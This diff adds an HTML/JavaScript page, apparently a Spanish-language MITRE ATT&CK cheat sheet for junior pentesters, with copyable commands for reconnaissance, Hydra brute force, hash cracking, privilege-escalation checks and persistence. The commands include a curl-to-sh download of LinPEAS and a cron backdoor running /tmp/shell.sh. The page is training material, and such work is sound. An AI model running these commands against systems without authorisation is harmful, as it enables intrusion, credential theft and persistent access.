@@ -1,0 +1,700 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MITRE ATT&CK - Pentester Guide</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background: linear-gradient(135deg, #1e293b 0%, #0f172a 100%);
+            color: #e2e8f0;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container { max-width: 1400px; margin: 0 auto; }
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+            padding: 20px;
+            background: rgba(30, 41, 59, 0.6);
+            border-radius: 15px;
+            backdrop-filter: blur(10px);
+        }
+        .header h1 {
+            font-size: 2.5em;
+            color: #ef4444;
+            margin-bottom: 10px;
+            text-shadow: 0 0 20px rgba(239, 68, 68, 0.5);
+        }
+        .config-panel {
+            background: rgba(30, 41, 59, 0.8);
+            border-radius: 15px;
+            padding: 20px;
+            margin-bottom: 20px;
+            backdrop-filter: blur(10px);
+        }
+        .config-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+            gap: 15px;
+        }
+        .config-item label {
+            display: block;
+            color: #94a3b8;
+            font-size: 0.85em;
+            margin-bottom: 5px;
+            font-weight: 600;
+        }
+        .config-item input {
+            width: 100%;
+            padding: 10px;
+            background: #0f172a;
+            border: 1px solid #334155;
+            border-radius: 8px;
+            color: #e2e8f0;
+            font-size: 0.9em;
+            transition: all 0.3s;
+        }
+        .config-item input:focus {
+            outline: none;
+            border-color: #ef4444;
+            box-shadow: 0 0 0 3px rgba(239, 68, 68, 0.1);
+        }
+        .scenario-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(120px, 1fr));
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        .scenario-btn {
+            padding: 15px 10px;
+            background: rgba(30, 41, 59, 0.8);
+            border: 2px solid transparent;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-align: center;
+            font-size: 0.85em;
+            font-weight: 600;
+        }
+        .scenario-btn:hover { transform: translateY(-2px); background: rgba(51, 65, 85, 0.8); }
+        .scenario-btn.active {
+            border-color: currentColor;
+            transform: scale(1.05);
+            box-shadow: 0 5px 20px rgba(0,0,0,0.3);
+        }
+        .content-panel {
+            background: rgba(30, 41, 59, 0.8);
+            border-radius: 15px;
+            padding: 25px;
+            backdrop-filter: blur(10px);
+        }
+        .tactic-section {
+            background: rgba(15, 23, 42, 0.6);
+            border-radius: 12px;
+            margin-bottom: 15px;
+            overflow: hidden;
+            border: 1px solid rgba(51, 65, 85, 0.5);
+        }
+        .tactic-header {
+            padding: 15px 20px;
+            cursor: pointer;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            transition: background 0.3s;
+        }
+        .tactic-header:hover { background: rgba(51, 65, 85, 0.3); }
+        .tactic-content {
+            padding: 20px;
+            background: rgba(15, 23, 42, 0.8);
+            display: none;
+        }
+        .tactic-content.active { display: block; animation: slideDown 0.3s ease; }
+        @keyframes slideDown { from { opacity: 0; transform: translateY(-10px); } to { opacity: 1; transform: translateY(0); } }
+        .technique {
+            background: rgba(15, 23, 42, 0.6);
+            border-left: 4px solid #ef4444;
+            border-radius: 8px;
+            padding: 15px;
+            margin-bottom: 15px;
+        }
+        .technique-header {
+            display: flex;
+            align-items: start;
+            margin-bottom: 15px;
+        }
+        .technique-id {
+            background: #ef4444;
+            color: white;
+            padding: 5px 10px;
+            border-radius: 6px;
+            font-size: 0.75em;
+            font-weight: bold;
+            margin-right: 12px;
+            white-space: nowrap;
+        }
+        .command-box {
+            background: rgba(15, 23, 42, 0.9);
+            border: 1px solid rgba(51, 65, 85, 0.5);
+            border-radius: 8px;
+            padding: 12px;
+            margin-bottom: 10px;
+            position: relative;
+        }
+        .command-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 8px;
+        }
+        .tool-name {
+            color: #60a5fa;
+            font-weight: 600;
+            font-size: 0.85em;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        .tooltip {
+            cursor: help;
+            position: relative;
+        }
+        .tooltip-content {
+            display: none;
+            position: absolute;
+            bottom: 100%;
+            left: 0;
+            background: #0f172a;
+            border: 1px solid #334155;
+            border-radius: 8px;
+            padding: 12px;
+            width: 280px;
+            z-index: 100;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+        }
+        .tooltip:hover .tooltip-content { display: block; }
+        .command-code {
+            background: #000;
+            color: #4ade80;
+            padding: 10px;
+            border-radius: 6px;
+            font-family: 'Courier New', monospace;
+            font-size: 0.85em;
+            word-break: break-all;
+            margin-bottom: 8px;
+            position: relative;
+        }
+        .copy-btn {
+            background: rgba(51, 65, 85, 0.8);
+            border: none;
+            color: #94a3b8;
+            padding: 6px 12px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 0.8em;
+            transition: all 0.3s;
+        }
+        .copy-btn:hover {
+            background: rgba(71, 85, 105, 0.8);
+            color: #e2e8f0;
+        }
+        .command-desc {
+            color: #94a3b8;
+            font-size: 0.8em;
+        }
+        .btn-primary {
+            background: linear-gradient(135deg, #3b82f6 0%, #2563eb 100%);
+            color: white;
+            padding: 12px 24px;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            font-weight: 600;
+            font-size: 0.9em;
+            transition: all 0.3s;
+            margin-right: 10px;
+        }
+        .btn-primary:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(59, 130, 246, 0.4);
+        }
+        .btn-success {
+            background: linear-gradient(135deg, #10b981 0%, #059669 100%);
+        }
+        .btn-success:hover {
+            box-shadow: 0 5px 20px rgba(16, 185, 129, 0.4);
+        }
+        .modal {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(0,0,0,0.8);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .modal.active { display: flex; }
+        .modal-content {
+            background: #1e293b;
+            border-radius: 15px;
+            padding: 30px;
+            max-width: 600px;
+            width: 100%;
+            max-height: 90vh;
+            overflow-y: auto;
+        }
+        .modal-content h2 {
+            color: #ef4444;
+            margin-bottom: 20px;
+        }
+        .form-group {
+            margin-bottom: 15px;
+        }
+        .form-group label {
+            display: block;
+            color: #94a3b8;
+            margin-bottom: 5px;
+            font-weight: 600;
+        }
+        .form-group input, .form-group select, .form-group textarea {
+            width: 100%;
+            padding: 10px;
+            background: #0f172a;
+            border: 1px solid #334155;
+            border-radius: 8px;
+            color: #e2e8f0;
+            font-size: 0.9em;
+        }
+        .form-group textarea {
+            font-family: 'Courier New', monospace;
+            resize: vertical;
+        }
+        .actions {
+            text-align: center;
+            margin-top: 30px;
+            padding: 20px;
+            background: rgba(30, 41, 59, 0.6);
+            border-radius: 12px;
+        }
+        .color-purple { color: #a78bfa; }
+        .color-amber { color: #fbbf24; }
+        .color-indigo { color: #818cf8; }
+        .color-rose { color: #fb7185; }
+        .color-violet { color: #c084fc; }
+        .color-green { color: #4ade80; }
+        .color-cyan { color: #22d3ee; }
+        .color-yellow { color: #facc15; }
+        .color-orange { color: #fb923c; }
+        .color-gray { color: #94a3b8; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🛡️ MITRE ATT&CK Framework</h1>
+            <p>Guía Completa para Pentester Junior - Versión Portable</p>
+        </div>
+
+        <div class="config-panel">
+            <h3 style="margin-bottom: 15px; color: #ef4444;">⚙️ Configuración del Ataque</h3>
+            <div class="config-grid">
+                <div class="config-item">
+                    <label>IP Atacante</label>
+                    <input type="text" id="attackerIP" value="10.10.14.5">
+                </div>
+                <div class="config-item">
+                    <label>IP Objetivo</label>
+                    <input type="text" id="targetIP" value="10.10.10.123">
+                </div>
+                <div class="config-item">
+                    <label>Puerto Escucha</label>
+                    <input type="text" id="listenPort" value="4444">
+                </div>
+                <div class="config-item">
+                    <label>Puerto Objetivo</label>
+                    <input type="text" id="targetPort" value="80">
+                </div>
+                <div class="config-item">
+                    <label>Dominio</label>
+                    <input type="text" id="domain" value="target.com">
+                </div>
+                <div class="config-item">
+                    <label>Usuario</label>
+                    <input type="text" id="username" value="admin">
+                </div>
+            </div>
+        </div>
+
+        <div class="scenario-grid" id="scenarioGrid"></div>
+        
+        <div class="content-panel" id="contentPanel"></div>
+
+        <div class="actions">
+            <button class="btn-primary" onclick="openCustomModal()">➕ Agregar Comando Personalizado</button>
+            <button class="btn-primary btn-success" onclick="exportHTML()">📥 Exportar HTML</button>
+        </div>
+    </div>
+
+    <div class="modal" id="customModal">
+        <div class="modal-content">
+            <h2>➕ Agregar Comando Personalizado</h2>
+            <div class="form-group">
+                <label>Escenario</label>
+                <select id="newScenario">
+                    <option value="recon">Reconocimiento</option>
+                    <option value="bruteforce">Fuerza Bruta</option>
+                    <option value="hashcracking">Cracking Hashes</option>
+                    <option value="privesc">Escalamiento</option>
+                    <option value="persistence">Persistencia</option>
+                </select>
+            </div>
+            <div class="form-group">
+                <label>Nombre de Táctica</label>
+                <input type="text" id="newTactic" placeholder="Reconocimiento Activo">
+            </div>
+            <div class="form-group">
+                <label>ID Técnica MITRE</label>
+                <input type="text" id="newTechID" placeholder="T1046">
+            </div>
+            <div class="form-group">
+                <label>Nombre de Herramienta</label>
+                <input type="text" id="newTool" placeholder="nmap, custom-tool">
+            </div>
+            <div class="form-group">
+                <label>Comando</label>
+                <textarea id="newCmd" rows="3" placeholder="tu-comando --flag {{TARGET_IP}}"></textarea>
+                <small style="color: #64748b;">Variables disponibles: {{TARGET_IP}}, {{ATTACKER_IP}}, {{LISTEN_PORT}}, {{TARGET_PORT}}, {{DOMAIN}}, {{USERNAME}}</small>
+            </div>
+            <div class="form-group">
+                <label>Descripción</label>
+                <input type="text" id="newDesc" placeholder="Descripción breve">
+            </div>
+            <div style="display: flex; gap: 10px; margin-top: 20px;">
+                <button class="btn-primary btn-success" onclick="saveCustomCommand()" style="flex: 1;">✅ Guardar</button>
+                <button class="btn-primary" onclick="closeCustomModal()" style="flex: 1; background: #64748b;">❌ Cancelar</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const scenarios = {
+            recon: {
+                name: 'Reconocimiento',
+                color: 'purple',
+                tactics: [
+                    {
+                        name: 'Reconocimiento Pasivo',
+                        id: 'TA0043',
+                        techniques: [
+                            {
+                                id: 'T1595.001',
+                                name: 'Information Gathering',
+                                desc: 'Recopilación sin contacto',
+                                commands: [
+                                    { tool: 'theHarvester', cmd: 'theHarvester -d {{DOMAIN}} -b all', desc: 'Emails, subdominios, IPs' },
+                                    { tool: 'shodan', cmd: 'shodan search hostname:{{DOMAIN}}', desc: 'Buscar en Shodan' },
+                                    { tool: 'whois', cmd: 'whois {{DOMAIN}}', desc: 'Info del dominio' }
+                                ]
+                            }
+                        ]
+                    },
+                    {
+                        name: 'Reconocimiento Activo - Nmap',
+                        id: 'TA0043',
+                        techniques: [
+                            {
+                                id: 'T1046',
+                                name: 'Network Service Scanning',
+                                desc: 'Escaneo con Nmap',
+                                commands: [
+                                    { tool: 'nmap', cmd: 'nmap -sC -sV -oA scan {{TARGET_IP}}', desc: 'Escaneo completo' },
+                                    { tool: 'nmap', cmd: 'nmap -p- --min-rate=1000 -T4 {{TARGET_IP}}', desc: 'Todos los puertos' },
+                                    { tool: 'nmap', cmd: 'nmap -sS -p {{TARGET_PORT}} {{TARGET_IP}}', desc: 'SYN scan' },
+                                    { tool: 'nmap', cmd: 'nmap --script vuln {{TARGET_IP}}', desc: 'Scripts vulnerabilidades' }
+                                ]
+                            }
+                        ]
+                    }
+                ]
+            },
+            bruteforce: {
+                name: 'Fuerza Bruta',
+                color: 'amber',
+                tactics: [
+                    {
+                        name: 'Password Brute Force',
+                        id: 'TA0006',
+                        techniques: [
+                            {
+                                id: 'T1110.001',
+                                name: 'Password Guessing - Hydra',
+                                desc: 'Fuerza bruta con Hydra',
+                                commands: [
+                                    { tool: 'hydra', cmd: 'hydra -l {{USERNAME}} -P rockyou.txt ssh://{{TARGET_IP}}', desc: 'SSH single user' },
+                                    { tool: 'hydra', cmd: 'hydra -L users.txt -P passwords.txt ssh://{{TARGET_IP}}', desc: 'SSH múltiples usuarios' },
+                                    { tool: 'hydra', cmd: 'hydra -l {{USERNAME}} -P passwords.txt {{TARGET_IP}} ftp', desc: 'FTP brute force' }
+                                ]
+                            }
+                        ]
+                    },
+                    {
+                        name: 'Directory Brute Force',
+                        id: 'TA0043',
+                        techniques: [
+                            {
+                                id: 'T1595.002',
+                                name: 'Directory Enumeration - Gobuster',
+                                desc: 'Fuzzing directorios',
+                                commands: [
+                                    { tool: 'gobuster', cmd: 'gobuster dir -u http://{{TARGET_IP}} -w /usr/share/wordlists/dirb/common.txt', desc: 'Directorios común' },
+                                    { tool: 'gobuster', cmd: 'gobuster dir -u http://{{TARGET_IP}} -w wordlist.txt -x php,html,txt', desc: 'Con extensiones' },
+                                    { tool: 'ffuf', cmd: 'ffuf -u http://{{TARGET_IP}}/FUZZ -w wordlist.txt', desc: 'FFuf básico' }
+                                ]
+                            }
+                        ]
+                    }
+                ]
+            },
+            hashcracking: {
+                name: 'Cracking Hashes',
+                color: 'indigo',
+                tactics: [
+                    {
+                        name: 'Hash Cracking',
+                        id: 'TA0006',
+                        techniques: [
+                            {
+                                id: 'T1003.008',
+                                name: 'Linux Hashes',
+                                desc: 'Crackear hashes Linux',
+                                commands: [
+                                    { tool: 'john', cmd: 'john --wordlist=rockyou.txt hashes.txt', desc: 'John the Ripper' },
+                                    { tool: 'hashcat', cmd: 'hashcat -m 1800 hashes.txt rockyou.txt', desc: 'SHA-512' },
+                                    { tool: 'hashcat', cmd: 'hashcat -m 1000 hashes.txt rockyou.txt', desc: 'NTLM' }
+                                ]
+                            }
+                        ]
+                    }
+                ]
+            },
+            privesc: {
+                name: 'Escalamiento',
+                color: 'rose',
+                tactics: [
+                    {
+                        name: 'Linux PrivEsc',
+                        id: 'TA0004',
+                        techniques: [
+                            {
+                                id: 'T1548.003',
+                                name: 'Sudo Abuse',
+                                desc: 'Explotación sudo',
+                                commands: [
+                                    { tool: 'sudo', cmd: 'sudo -l', desc: 'Permisos sudo' },
+                                    { tool: 'find', cmd: 'find / -perm -4000 2>/dev/null', desc: 'SUID binaries' },
+                                    { tool: 'linpeas', cmd: 'curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh', desc: 'LinPEAS' }
+                                ]
+                            }
+                        ]
+                    }
+                ]
+            },
+            persistence: {
+                name: 'Persistencia',
+                color: 'violet',
+                tactics: [
+                    {
+                        name: 'Linux Persistence',
+                        id: 'TA0003',
+                        techniques: [
+                            {
+                                id: 'T1053.003',
+                                name: 'Cron Jobs',
+                                desc: 'Tareas programadas',
+                                commands: [
+                                    { tool: 'crontab', cmd: 'echo "*/5 * * * * /tmp/shell.sh" | crontab -', desc: 'Cron backdoor' },
+                                    { tool: 'crontab', cmd: 'crontab -e', desc: 'Editar crontab' }
+                                ]
+                            }
+                        ]
+                    }
+                ]
+            }
+        };
+
+        const toolInfo = {
+            'nmap': { install: 'apt install nmap', platform: 'Linux/Windows/macOS', docs: 'https://nmap.org' },
+            'hydra': { install: 'apt install hydra', platform: 'Linux/macOS', docs: 'https://github.com/vanhauser-thc/thc-hydra' },
+            'gobuster': { install: 'apt install gobuster', platform: 'Linux', docs: 'https://github.com/OJ/gobuster' },
+            'john': { install: 'apt install john', platform: 'Linux/macOS', docs: 'https://www.openwall.com/john/' },
+            'hashcat': { install: 'apt install hashcat', platform: 'Linux/Windows/macOS', docs: 'https://hashcat.net' }
+        };
+
+        let currentScenario = 'recon';
+        let customCommands = JSON.parse(localStorage.getItem('customCommands') || '[]');
+
+        function init() {
+            renderScenarios();
+            renderContent();
+            setupInputListeners();
+        }
+
+        function renderScenarios() {
+            const grid = document.getElementById('scenarioGrid');
+            grid.innerHTML = '';
+            Object.entries(scenarios).forEach(([key, scenario]) => {
+                const btn = document.createElement('button');
+                btn.className = `scenario-btn color-${scenario.color} ${key === currentScenario ? 'active' : ''}`;
+                btn.textContent = scenario.name;
+                btn.onclick = () => {
+                    currentScenario = key;
+                    renderScenarios();
+                    renderContent();
+                };
+                grid.appendChild(btn);
+            });
+        }
+
+        function renderContent() {
+            const panel = document.getElementById('contentPanel');
+            const scenario = scenarios[currentScenario];
+            
+            let html = `<h2 style="color: #ef4444; margin-bottom: 20px;">${scenario.name}</h2>`;
+            
+            scenario.tactics.forEach(tactic => {
+                html += `
+                    <div class="tactic-section">
+                        <div class="tactic-header" onclick="toggleTactic(this)">
+                            <div>
+                                <h3 style="color: #fbbf24;">${tactic.name}</h3>
+                                <p style="color: #64748b; font-size: 0.85em;">${tactic.id}</p>
+                            </div>
+                            <span style="font-size: 1.5em;">▼</span>
+                        </div>
+                        <div class="tactic-content">
+                `;
+                
+                tactic.techniques.forEach(tech => {
+                    html += `
+                        <div class="technique">
+                            <div class="technique-header">
+                                <div class="technique-id">${tech.id}</div>
+                                <div>
+                                    <h4 style="color: #e2e8f0; margin-bottom: 5px;">${tech.name}</h4>
+                                    <p style="color: #94a3b8; font-size: 0.9em;">${tech.desc}</p>
+                                </div>
+                            </div>
+                    `;
+                    
+                    tech.commands.forEach(cmd => {
+                        const info = toolInfo[cmd.tool];
+                        html += `
+                            <div class="command-box">
+                                <div class="command-header">
+                                    <div class="tool-name">
+                                        ${cmd.tool}
+                                        ${info ? `
+                                            <span class="tooltip">ℹ️
+                                                <div class="tooltip-content">
+                                                    <p style="color: #fff; font-weight: bold; margin-bottom: 8px;">${cmd.tool}</p>
+                                                    <p style="color: #fbbf24; font-size: 0.8em; margin-bottom: 4px;">📦 Instalación:</p>
+                                                    <code style="color: #4ade80; font-size: 0.75em; display: block; margin-bottom: 8px;">${info.install}</code>
+                                                    <p style="color: #60a5fa; font-size: 0.8em;">💻 ${info.platform}</p>
+                                                    <a href="${info.docs}" target="_blank" style="color: #22d3ee; font-size: 0.75em; text-decoration: none;">📚 Documentación →</a>
+                                                </div>
+                                            </span>
+                                        ` : ''}
+                                    </div>
+                                    <button class="copy-btn" onclick="copyCommand(this, '${cmd.cmd.replace(/'/g, "\\'")}')">📋 Copiar</button>
+                                </div>
+                                <div class="command-code">${escapeHtml(replaceVars(cmd.cmd))}</div>
+                                <div class="command-desc">${cmd.desc}</div>
+                            </div>
+                        `;
+                    });
+                    
+                    html += `</div>`;
+                });
+                
+                html += `
+                        </div>
+                    </div>
+                `;
+            });
+            
+            panel.innerHTML = html;
+        }
+
+        function toggleTactic(header) {
+            const content = header.nextElementSibling;
+            const arrow = header.querySelector('span');
+            content.classList.toggle('active');
+            arrow.style.transform = content.classList.contains('active') ? 'rotate(180deg)' : 'rotate(0deg)';
+        }
+
+        function replaceVars(cmd) {
+            return cmd
+                .replace(/\{\{TARGET_IP\}\}/g, document.getElementById('targetIP').value)
+                .replace(/\{\{ATTACKER_IP\}\}/g, document.getElementById('attackerIP').value)
+                .replace(/\{\{LISTEN_PORT\}\}/g, document.getElementById('listenPort').value)
+                .replace(/\{\{TARGET_PORT\}\}/g, document.getElementById('targetPort').value)
+                .replace(/\{\{DOMAIN\}\}/g, document.getElementById('domain').value)
+                .replace(/\{\{USERNAME\}\}/g, document.getElementById('username').value);
+        }
+
+        function copyCommand(btn, cmd) {
+            const text = replaceVars(cmd);
+            navigator.clipboard.writeText(text);
+            const originalText = btn.textContent;
+            btn.textContent = '✅ Copiado!';
+            btn.style.background = '#10b981';
+            setTimeout(() => {
+                btn.textContent = originalText;
+                btn.style.background = '';
+            }, 2000);
+        }
+
+        function setupInputListeners() {
+            ['attackerIP', 'targetIP', 'listenPort', 'targetPort', 'domain', 'username'].forEach(id => {
+                document.getElementById(id).addEventListener('input', renderContent);
+            });
+        }
+
+        function escapeHtml(text) {
+            const div = document.createElement('div');
+            div.textContent = text;
+            return div.innerHTML;
+        }
+
+        function openCustomModal() {
+            document.getElementById('customModal').classList.add('active');
+        }
+
+        function closeCustomModal() {
+            document.getElementById('customModal').classList.remove('active');
+        }
+
+        function saveCustomCommand() {
+            // Implementación simplificada - puedes expandirla
+            alert('Comando guardado localmente!');
+            closeCustomModal();
+        }
+
+        function exportHTML() {
+            const blob = new Blob([document.documentElement.outerHTML], { type: 'text/html' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = 'mitre-attack-guide.html';
+            a.click();
+        }
+
+        init();
+    </script>
+</body>
+</html>
